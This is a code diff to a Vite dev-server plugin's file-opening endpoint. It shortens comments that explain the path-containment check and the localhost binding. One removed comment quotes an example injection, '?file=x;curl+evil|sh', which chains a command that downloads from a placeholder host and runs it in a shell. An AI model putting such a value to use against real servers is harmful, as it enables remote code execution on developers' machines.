@@ -25,12 +25,7 @@ export function cossackDevTools(port = 3333): Plugin {
         if (parsedUrl.pathname === '/open') {
           const file = parsedUrl.query.file;
           if (file) {
-            // SECURITY: resolve the requested file and refuse anything outside
-            // the project root. Combined with shell:false (no shell
-            // interpretation of the arg) and binding to 127.0.0.1, this closes
-            // the previous arbitrary-command-execution vector where any visited
-            // webpage could POST ?file=x;curl+evil|sh to the all-interfaces
-            // dev server.
+            // Any web page can send a request to this port, so refuse files outside the project.
             const resolved = path.resolve(projectRoot, String(file));
             if (resolved !== projectRoot && !resolved.startsWith(projectRoot + path.sep)) {
               res.statusCode = 403;
@@ -54,8 +49,6 @@ export function cossackDevTools(port = 3333): Plugin {
         }
       });
 
-      // Bind to localhost only so only local processes (not other machines on
-      // the network) can reach the dev-only editor launcher.
       viteServer.httpServer?.once('close', () => server.close());
       server.listen(PORT, '127.0.0.1', () => {
         const address = server.address();
